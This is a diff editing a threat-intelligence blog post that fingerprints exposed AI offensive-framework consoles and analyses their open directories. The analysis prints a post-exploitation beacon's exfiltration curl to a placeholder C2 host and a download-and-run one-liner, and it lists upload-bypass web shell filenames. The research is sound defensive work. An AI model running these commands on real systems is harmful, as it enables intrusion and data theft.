@@ -4,7 +4,7 @@ date: 2026-12-14
 summary: "Using Athar's console fingerprints on Censys, we found 90 AI red-team consoles that serve an open directory from the same IP, and read what those directories reveal about their operators."
 author: "Gameel Ali"
 tags: [threat-hunting, censys, athar, ai, open-directory, artex]
-titleImage: /images/blog/lo-p1-figure-02.png
+titleImage: /images/blog/lo-p1-title.png
 draft: true
 ---
 
@@ -12,7 +12,7 @@ draft: true
 
 ## Executive summary
 
-Agentic offensive frameworks (AOFs) are LLM-driven consoles that automate reconnaissance, exploitation and reporting. They have moved from research projects to operational tooling. Their infrastructure is now observable at internet scale, and so are their operators' mistakes.
+Agentic offensive frameworks (AOFs) are LLM-driven consoles that automate reconnaissance, exploitation and reporting. They are no longer only research projects: ARTEX, for example, has been [used in intrusions against South Korean financial organisations](https://hunt.io/blog/artex-south-korea-bank-infrastructure). Their infrastructure is now observable at internet scale, and so are their operators' mistakes.
 
 Using passive [Censys](https://platform.censys.io) data and console fingerprints from the open-source [Athar](https://github.com/Athar-HQ/Athar) rule collection, we identified **90 hosts** across five AOF families that serve the framework console and an open directory from the same IP address. On the hosts we examined in depth, the exposed directories revealed [tunnelling tools, out-of-band callback listeners, credential-validation output and a TLS private key](#antifox-an-operators-entire-working-directory-exposed). They also showed [a post-exploitation beacon aimed at Java applications](#artex-one-script-that-profiles-its-victim), [a step-by-step takeover of a Strapi CMS admin panel](#artex-inside-a-strapi-cms-takeover), [a Windows privilege-escalation kit](#cyberstrikeai-a-windows-post-exploitation-kit-on-standby), and [a full CyberStrikeAI backup with its database](#cyberstrikeai-the-whole-platform-up-for-download), mirrored on four hosts.
 
@@ -32,7 +32,7 @@ AOF consoles are typically self-hosted web applications. The same code is freque
 
 ### Athar: portable fingerprints for hunting
 
-[Athar](https://github.com/Athar-HQ/Athar) is an open-source service-fingerprinting project. Florian Roth ([@cyb3rops](https://github.com/Neo23x0)) authored its specification and CLI, and Gameel Ali ([@MalGamy12](https://github.com/MalGamy12)) leads its rules and research. Athar defines a draft standard for portable YAML rules. Each rule describes one network service by what it exposes on the wire, such as page titles, headers, favicons, TLS certificates and banners. Rules use Sigma-style detection logic and carry their own test cases. From a single rule, the Athar CLI can:
+[Athar](https://github.com/Athar-HQ/Athar) is an open-source service-fingerprinting project. Florian Roth ([@Neo23x0](https://github.com/Neo23x0)) authored its specification and CLI, and Gameel Ali ([@MalGamy12](https://github.com/MalGamy12)) leads its rules and research. Athar defines a draft standard for portable YAML rules. Each rule describes one network service by what it exposes on the wire, such as page titles, headers, favicons, TLS certificates and banners. Rules use Sigma-style detection logic and carry their own test cases. From a single rule, the Athar CLI can:
 
 - **convert** it into queries for Censys, Shodan, FOFA, ZoomEye, Modat Magnify, urlscan.io and Hunt.io, each labelled with how faithfully it carries the rule;
 - **export** it as a Nuclei template or an Nmap script;
@@ -73,7 +73,7 @@ and (host.services.endpoints.http.html_title: "Index of /"
 
 Censys also offers an `OPEN_DIRECTORY` label to all Platform users. Customers with the Adversary Investigation module also get parsed listing metadata (`open_directory.files.*`) and a **Suspicious Directory** threat tag ([Censys docs](https://docs.censys.com/docs/platform-open-directory-data-threats)). This first pass matched on page titles because they are transparent and available on every account tier. A variant based on the label is planned.
 
-Counts were collected on 14 December 2026. No IP addresses or hostnames are published, and every screenshot was redacted in the browser before capture.
+Counts were collected on 14 December 2026. No IP addresses or hostnames of the hosts we found are published in either part of this series, because some of them expose data that belongs to third parties. The screenshots are redacted accordingly.
 
 ## Findings
 
@@ -98,7 +98,16 @@ ARTEX is the largest and most dispersed cluster in the dataset, with hosts acros
 **Hunting query (Censys CenQL).** The query below reproduces this result set and can be dropped into your own tooling. [Run it in Censys ↗](https://platform.censys.io/search?q=%28host.services%3A%20%28%28endpoints.http.favicons.hash_shodan%20%3D%20%22-576220750%22%20or%20endpoints.http.favicons.hash_shodan%20%3D%20%22-1898746557%22%29%20and%20not%20endpoints.http.html_title%3A%20%22ScopeWeaver%22%29%20or%20%28%28web.endpoints.http.favicons.hash_shodan%20%3D%20%22-576220750%22%20or%20web.endpoints.http.favicons.hash_shodan%20%3D%20%22-1898746557%22%29%20and%20not%20web.endpoints.http.html_title%3A%20%22ScopeWeaver%22%29%29%20and%20%28host.services.endpoints.http.html_title%3A%20%22Index%20of%20/%22%20or%20host.services.endpoints.http.html_title%3A%20%22Directory%20listing%20for%20/%22%29)
 
 ```
-(host.services: ((endpoints.http.favicons.hash_shodan = "-576220750" or endpoints.http.favicons.hash_shodan = "-1898746557") and not endpoints.http.html_title: "ScopeWeaver") or ((web.endpoints.http.favicons.hash_shodan = "-576220750" or web.endpoints.http.favicons.hash_shodan = "-1898746557") and not web.endpoints.http.html_title: "ScopeWeaver")) and (host.services.endpoints.http.html_title: "Index of /" or host.services.endpoints.http.html_title: "Directory listing for /")
+(host.services: ((endpoints.http.favicons.hash_shodan = "-576220750"
+    or endpoints.http.favicons.hash_shodan = "-1898746557")
+    and not endpoints.http.html_title: "ScopeWeaver")
+  or ((web.endpoints.http.favicons.hash_shodan = "-576220750"
+    or web.endpoints.http.favicons.hash_shodan = "-1898746557")
+    and not web.endpoints.http.html_title: "ScopeWeaver"))
+and (
+  host.services.endpoints.http.html_title: "Index of /"
+  or host.services.endpoints.http.html_title: "Directory listing for /"
+)
 ```
 
 **CyberStrikeAI** is the second-largest family, with 16 co-located hosts by 15 December 2026. Figure 4 shows the top result.
@@ -107,21 +116,28 @@ ARTEX is the largest and most dispersed cluster in the dataset, with hosts acros
 
 *Figure 4. Top CyberStrikeAI result: the console favicon on port 8080 and a Python directory listing on port 8888 (IP redacted).*
 
-CyberStrikeAI's hosts are concentrated in East and Southeast Asia, with a single deployment in North America. The top result is a Linux VPS at a Vietnamese hosting provider. It matches the console favicon on port 8080 and a Python directory listing on port 8888, behind an HAProxy front end and a login page. Regional concentration of this kind suggests a geographically bounded user community, which is useful context for attribution.
+CyberStrikeAI's hosts are concentrated in East and Southeast Asia, with a single deployment in North America. The top result is a Linux VPS at a Vietnamese hosting provider. It matches the console favicon on port 8080 and a Python directory listing on port 8888, behind an HAProxy front end and a login page. Server location does not show where the users are, so this says more about hosting choices than about who runs the platform.
 
 **Hunting query (Censys CenQL).** The query below reproduces this result set and can be dropped into your own tooling. [Run it in Censys ↗](https://platform.censys.io/search?q=%28host.services%3A%20%28endpoints.http.favicons.hash_shodan%20%3D%20%22-1349384020%22%20or%20endpoints.http.favicons.hash_shodan%20%3D%20%22-1938875522%22%29%20or%20%28web.endpoints.http.favicons.hash_shodan%20%3D%20%22-1349384020%22%20or%20web.endpoints.http.favicons.hash_shodan%20%3D%20%22-1938875522%22%29%29%20and%20%28host.services.endpoints.http.html_title%3A%20%22Index%20of%20/%22%20or%20host.services.endpoints.http.html_title%3A%20%22Directory%20listing%20for%20/%22%29)
 
 ```
-(host.services: (endpoints.http.favicons.hash_shodan = "-1349384020" or endpoints.http.favicons.hash_shodan = "-1938875522") or (web.endpoints.http.favicons.hash_shodan = "-1349384020" or web.endpoints.http.favicons.hash_shodan = "-1938875522")) and (host.services.endpoints.http.html_title: "Index of /" or host.services.endpoints.http.html_title: "Directory listing for /")
+(host.services: (endpoints.http.favicons.hash_shodan = "-1349384020"
+    or endpoints.http.favicons.hash_shodan = "-1938875522")
+  or (web.endpoints.http.favicons.hash_shodan = "-1349384020"
+    or web.endpoints.http.favicons.hash_shodan = "-1938875522"))
+and (
+  host.services.endpoints.http.html_title: "Index of /"
+  or host.services.endpoints.http.html_title: "Directory listing for /"
+)
 ```
 
-#### All CyberStrikeAI results, host by host
+### All CyberStrikeAI results, host by host
 
 By 15 December 2026 the CyberStrikeAI result set had grown to 16 hosts. We reviewed the stored Censys record for every one of them. The table summarises what each exposes, with addresses withheld and hosts that serve identical content grouped together.
 
 | Hosts | Location and network | Console port | Listing port(s) | What the open directory holds | Our read |
 | --- | --- | --- | --- | --- | --- |
-| 4 | Hong Kong, CTG Server (adjacent addresses) | 443 | 8899 | `csai-20261204-075820.tgz` (148 MB) and `csai-db-20261204-075820.db.gz` (129 MB) | Full platform backup and database dump, mirrored by one operator |
+| 4 | Hong Kong, CTG Server (adjacent addresses) | 443 | 8899 | `csai-<timestamp>.tgz` (148 MB) and `csai-db-<timestamp>.db.gz` (129 MB) | Apparently a full platform backup and database dump, mirrored by one operator |
 | 1 | Hong Kong, UCloud | 8080 | 80, 8000, 8001, 8088, 8448, 18080 | 315 files: beacons and implants, FOFA queries for MLflow servers, Nacos scanners and a note titled "Nacos 3.2.4 0day vulnerability report", JDWP exploitation scripts, a Groovy RCE proof of concept, a CVE-2024-36104 script, Dify and Langflow reconnaissance, CTF flag files | The busiest workspace in the family, aimed largely at AI and Java infrastructure |
 | 1 | Singapore, Alibaba Cloud | 8080 | 80, 8000, 8123, 8899 | 101 files: subdomain and directory brute-forcing, JWT forging, SQL injection probing, a Spring Boot Actuator environment dump, a Struts2 test suite, captcha samples and two finished penetration-test reports | An active web-application intrusion workspace |
 | 2 | Hong Kong, NetSec (adjacent addresses) | 8080 | 80 and 9090 | 25 files: one web shell saved under many names that evade upload filters (`zz.php.`, `zz.php%20`, `zz.php5`, `zz.phtml`, `zz.asp`, `zz.aspx`), a `web.config` and an image probe | An upload-bypass fuzzing kit, mirrored on two hosts |
@@ -154,7 +170,16 @@ PentAGI's six hosts sit in south-eastern Europe, mainland China and the Singapor
 **Hunting query (Censys CenQL).** The query below reproduces this result set and can be dropped into your own tooling. [Run it in Censys ↗](https://platform.censys.io/search?q=%28host.services%3A%20%28endpoints.http.favicons.hash_shodan%20%3D%20%221567951828%22%20or%20endpoints.http.favicons.hash_shodan%20%3D%20%22535491455%22%20or%20endpoints.http.favicons.hash_shodan%20%3D%20%22-1596753120%22%29%20or%20%28web.endpoints.http.favicons.hash_shodan%20%3D%20%221567951828%22%20or%20web.endpoints.http.favicons.hash_shodan%20%3D%20%22535491455%22%20or%20web.endpoints.http.favicons.hash_shodan%20%3D%20%22-1596753120%22%29%29%20and%20%28host.services.endpoints.http.html_title%3A%20%22Index%20of%20/%22%20or%20host.services.endpoints.http.html_title%3A%20%22Directory%20listing%20for%20/%22%29)
 
 ```
-(host.services: (endpoints.http.favicons.hash_shodan = "1567951828" or endpoints.http.favicons.hash_shodan = "535491455" or endpoints.http.favicons.hash_shodan = "-1596753120") or (web.endpoints.http.favicons.hash_shodan = "1567951828" or web.endpoints.http.favicons.hash_shodan = "535491455" or web.endpoints.http.favicons.hash_shodan = "-1596753120")) and (host.services.endpoints.http.html_title: "Index of /" or host.services.endpoints.http.html_title: "Directory listing for /")
+(host.services: (endpoints.http.favicons.hash_shodan = "1567951828"
+    or endpoints.http.favicons.hash_shodan = "535491455"
+    or endpoints.http.favicons.hash_shodan = "-1596753120")
+  or (web.endpoints.http.favicons.hash_shodan = "1567951828"
+    or web.endpoints.http.favicons.hash_shodan = "535491455"
+    or web.endpoints.http.favicons.hash_shodan = "-1596753120"))
+and (
+  host.services.endpoints.http.html_title: "Index of /"
+  or host.services.endpoints.http.html_title: "Directory listing for /"
+)
 ```
 
 **Cairn** returned three co-located hosts. Figure 6 shows the top result.
@@ -168,7 +193,12 @@ Cairn's three hosts are split between Central Europe and Singapore. The top resu
 **Hunting query (Censys CenQL).** The query below reproduces this result set and can be dropped into your own tooling. [Run it in Censys ↗](https://platform.censys.io/search?q=%28host.services.endpoints.http.favicons.hash_shodan%20%3D%20%22762324858%22%20or%20web.endpoints.http.favicons.hash_shodan%20%3D%20%22762324858%22%29%20and%20%28host.services.endpoints.http.html_title%3A%20%22Index%20of%20/%22%20or%20host.services.endpoints.http.html_title%3A%20%22Directory%20listing%20for%20/%22%29)
 
 ```
-(host.services.endpoints.http.favicons.hash_shodan = "762324858" or web.endpoints.http.favicons.hash_shodan = "762324858") and (host.services.endpoints.http.html_title: "Index of /" or host.services.endpoints.http.html_title: "Directory listing for /")
+(host.services.endpoints.http.favicons.hash_shodan = "762324858"
+  or web.endpoints.http.favicons.hash_shodan = "762324858")
+and (
+  host.services.endpoints.http.html_title: "Index of /"
+  or host.services.endpoints.http.html_title: "Directory listing for /"
+)
 ```
 
 **AntiFox** returned a single co-located host, shown in Figure 7.
@@ -182,7 +212,12 @@ AntiFox returned a single host, on a low-cost US VPS provider. The console on po
 **Hunting query (Censys CenQL).** The query below reproduces this result set and can be dropped into your own tooling. [Run it in Censys ↗](https://platform.censys.io/search?q=%28host.services.endpoints.http.favicons.hash_shodan%20%3D%20%22-1356779733%22%20or%20web.endpoints.http.favicons.hash_shodan%20%3D%20%22-1356779733%22%29%20and%20%28host.services.endpoints.http.html_title%3A%20%22Index%20of%20/%22%20or%20host.services.endpoints.http.html_title%3A%20%22Directory%20listing%20for%20/%22%29)
 
 ```
-(host.services.endpoints.http.favicons.hash_shodan = "-1356779733" or web.endpoints.http.favicons.hash_shodan = "-1356779733") and (host.services.endpoints.http.html_title: "Index of /" or host.services.endpoints.http.html_title: "Directory listing for /")
+(host.services.endpoints.http.favicons.hash_shodan = "-1356779733"
+  or web.endpoints.http.favicons.hash_shodan = "-1356779733")
+and (
+  host.services.endpoints.http.html_title: "Index of /"
+  or host.services.endpoints.http.html_title: "Directory listing for /"
+)
 ```
 
 ## Deep dive: inside the open directories
@@ -262,7 +297,7 @@ Each probe writes a labelled section, so the report is easy to parse by machine,
 echo "=== JAVA ==="; ps -ef 2>/dev/null | grep -i java | grep -v grep | head -3
 ```
 
-Java is the only process the script searches for by name, and it keeps just the first three matches. This routine gives the operator's intent away. The entry point was almost certainly a Java web application, and the full command line captured here typically exposes `-D` system properties, `-jar` paths and configuration locations, sometimes with credentials embedded.
+Java is the only process the script searches for by name, and it keeps just the first three matches. This routine gives the operator's intent away. The entry point was probably a Java web application, and the full command line captured here typically exposes `-D` system properties, `-jar` paths and configuration locations, sometimes with credentials embedded.
 
 ```bash
 echo "=== PORTS ==="; (ss -lntp 2>/dev/null || netstat -lntp 2>/dev/null) | head -15
@@ -278,7 +313,7 @@ curl -s --max-time 8 "http://<C2>:8000/out/$B" >/dev/null 2>&1
 
 The report is base64-encoded into a single line, with a fallback for minimal `base64` builds that lack `-w0`, and appended to the URL path of one silent GET request to the staging server. No receiving endpoint is needed. Python's `http.server` logs every request line, 404s included, so the operator decodes the report straight from the server log while the victim sees nothing. The channel costs nothing, blends into ordinary web traffic and reuses a port that is already open.
 
-It is a post-exploitation triage beacon, not malware in the persistent sense. It is delivered by a one-liner such as `curl http://<C2>:8000/fj.sh | bash` immediately after remote code execution against a Java web application, and its output feeds the agent's next decision. The heavy use of fallbacks (`ss` or `netstat`, two `base64` forms, errors suppressed everywhere) reads like code written to run unattended across many unknown targets. That is exactly what an AI-driven framework needs.
+It is a post-exploitation triage beacon, not malware in the persistent sense. It is delivered by a one-liner such as `curl http://<C2>:8000/fj.sh | bash` immediately after remote code execution against a Java web application, and its output feeds the agent's next decision. The heavy use of fallbacks (`ss` or `netstat`, two `base64` forms, errors suppressed everywhere) reads like code written to run unattended across many unknown targets.
 
 **Indicators**
 
@@ -287,11 +322,11 @@ It is a post-exploitation triage beacon, not malware in the persistent sense. It
 | File path | `/tmp/fj_out.txt` | Collection file written on the victim |
 | URL pattern | `http://<C2>:8000/fj.sh` | Stage download |
 | URL pattern | `http://<C2>:8000/out/<base64>` | Exfiltration of the triage report |
-| Process chain | `java` → `sh` or `bash` → `curl` | Execution after remote code executio |
+| Process chain | `java` → `sh` or `bash` → `curl` | Execution after remote code execution |
 
 ### ARTEX: inside a Strapi CMS takeover
 
-A second ARTEX host shows what an agent's working directory looks like in the middle of an operation. Its Python listing on port 8000 holds 107 files, and nearly every name maps to a step against the admin panel of a Strapi headless CMS. The same host runs the ARTEX console on port 8787 and a small Python listener titled `SSRF-LISTENER` on port 8891. That title appears on no other host in Censys, which makes it a precise pivot.
+A second ARTEX host shows what an agent's working directory looks like in the middle of an operation. Its Python listing on port 8000 holds 107 files, and nearly every name maps to a step against the admin panel of a Strapi headless CMS. The same host runs the ARTEX console on port 8787 and a small Python listener for server-side request forgery (SSRF) callbacks on another port.
 
 ![Strapi takeover listing, part 1, with template backup, live_prod.log, plugin install and original_state highlighted](/images/blog/lo-p1-figure-13.png)
 
@@ -331,15 +366,15 @@ The most consequential exposure in the dataset is also the simplest listing: two
 
 ![CyberStrikeAI backup listing with the platform archive and database dump highlighted](/images/blog/lo-p1-figure-16.png)
 
-*Figure 16. The identical listing served by four* *CyberStrikeAI hosts: a 148 MB platform backup and a 129 MB database dump (IP redacted).*
+*Figure 16. The identical listing served by four CyberStrikeAI hosts: a 148 MB platform backup and a 129 MB database dump (IP and file timestamps redacted).*
 
-Four CyberStrikeAI hosts in the same /24 on one provider serve an identical `Index of /` listing on port 8899. It holds two files dated 5 December 2026: `csai-20261204-075820.tgz` (148 MB) and `csai-db-20261204-075820.db.gz` (129 MB). The names point to a full CyberStrikeAI installation backup and a dump of its database, both taken on 4 December. The console assets on these hosts carry version strings dated as late as 15 November 2026, for features such as a vulnerability workspace and a domain browser.
+Four CyberStrikeAI hosts in the same /24 on one provider serve an identical `Index of /` listing on port 8899. It holds two files dated 5 December 2026: `csai-<timestamp>.tgz` (148 MB) and `csai-db-<timestamp>.db.gz` (129 MB). The names point to a full CyberStrikeAI installation backup and a dump of its database, both taken on 4 December. The console assets on these hosts carry version strings dated as late as 15 November 2026, for features such as a vulnerability workspace and a domain browser.
 
 An AOF database typically holds projects, targets, task history and findings. If that is what this archive contains, it is the operator's entire operational record, published on four addresses. We did not download it. This is the most significant exposure in the dataset and should go to the hosting provider and a national CERT.
 
 ### A shared lineage
 
-ARTEX, AntiFox and ScopeWeaver appear to share one codebase, and Athar's ARTEX family rule already encodes this. Every rebrand of the console keeps the phrase "Autonomous Penetration Testing Console", or its Chinese or Korean translation, in the page title, so one condition catches them all. The AntiFox and ARTEX consoles examined above fit the pattern. Both consoles run on Next.js, listen on port 8787 and use the title `<NAME> — 自主渗透测试控制台`. ScopeWeaver's rule targets the same title, and ARTEX shares a favicon with ScopeWeaver. Treating these deployments as one family rather than separate tools means a single title condition can track them all:
+ARTEX, AntiFox and ScopeWeaver appear to share one codebase, and Athar's ARTEX family rule already encodes this. Most rebrands of the console keep the phrase "Autonomous Penetration Testing Console", in one of several languages, in the page title, so a title search finds most of them. OPX is an exception: it changes that part of the title and has its own rule. The AntiFox and ARTEX consoles examined above fit the pattern. Both consoles run on Next.js, listen on port 8787 and use the title `<NAME> — 自主渗透测试控制台`. ScopeWeaver's rule targets the same title, and ARTEX shares a favicon with ScopeWeaver. Treating these deployments as one family rather than separate tools means a title condition in each language can track most of them. For the Chinese title:
 
 ```
 host.services.endpoints.http.html_title: "自主渗透测试控制台"
@@ -350,6 +385,12 @@ Athar's query browser makes the family explicit. Its ARTEX entry lists AntiFox, 
 ![The ARTEX family entry in Athar's query browser](/images/blog/lo-p1-figure-17.png)
 
 *Figure 17. The ARTEX family entry in Athar's query browser: 16 Censys queries, covering AntiFox, OPX, ScopeWeaver and the console title in seven languages.*
+
+## Conclusion
+
+AI is compressing the time it takes to run an offensive operation, but it has not improved operator discipline. A small number of operators, most of them running ARTEX, serve their working files from the same host as their console. For hunters, that is a rare, passive, low-volume signal that turns an infrastructure fingerprint into visibility of what these frameworks are actually used for. Portable, tested rules such as Athar's make that visibility repeatable across search engines and durable across rebrands.
+
+*Continued in [Leaky Operators, Part 2: Re-running the Hunt on Hunt.io](/blog/leaky-operators-part-2-huntio/), which runs all 42 AOF families in Athar through Hunt.io, compares the results with the Censys counts above, covers Pojun and Nebula, and uses Hunt.io's AttackCapture copies to look inside the directories, including the full source of an ARTEX fork.*
 
 ## Appendix: console fingerprints
 
@@ -376,11 +417,6 @@ The open-directory clause from the methodology section is added to every fingerp
 - [Athar: portable service-fingerprinting rules](https://github.com/Athar-HQ/Athar), source of every console fingerprint and converted query
 - [Athar query browser, offensive tools on Censys](https://athar-hq.github.io/Athar/#t=censys&c=offensive-tool)
 - [Censys: Open Directory Data and Threats](https://docs.censys.com/docs/platform-open-directory-data-threats)
+- [Hunt.io: ARTEX infrastructure in the South Korean financial-sector intrusions](https://hunt.io/blog/artex-south-korea-bank-infrastructure)
 - [NVD: CVE-2023-22621](https://nvd.nist.gov/vuln/detail/CVE-2023-22621)
 - Censys Platform search results and stored host records, collected 14 and 15 December 2026
-
-## Conclusion
-
-AI is compressing the time it takes to run an offensive operation, but it has not improved operator discipline. A small number of operators, most of them running ARTEX, serve their working files from the same host as their console. For hunters, that is a rare, passive, low-volume signal that turns an infrastructure fingerprint into visibility of what these frameworks are actually used for. Portable, tested rules such as Athar's make that visibility repeatable across search engines and durable across rebrands.
-
-*Continued in [Leaky Operators, Part 2: Re-running the Hunt on Hunt.io](/blog/leaky-operators-part-2-huntio/), which runs all 42 AOF families in Athar through Hunt.io, compares the results with the Censys counts above, covers Pojun and Nebula, and uses Hunt.io's AttackCapture copies to look inside the directories, including the full source of an ARTEX fork.*
